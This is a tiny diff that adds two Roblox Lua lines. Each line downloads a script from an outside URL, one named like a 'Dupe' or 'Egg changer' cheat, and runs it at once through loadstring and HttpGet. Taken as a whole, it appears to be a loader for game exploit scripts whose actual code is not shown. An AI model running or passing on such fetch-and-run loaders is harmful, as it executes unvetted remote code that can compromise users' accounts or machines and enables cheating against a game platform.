@@ -1,0 +1,2 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/DarkSpawnerGarden/Dupe/refs/heads/main/Egg%20changer"))()
+loadstring(game:HttpGet("https://api.rubis.app/v2/scrap/GBvbQBXvHNczJ5DR/raw", true))()
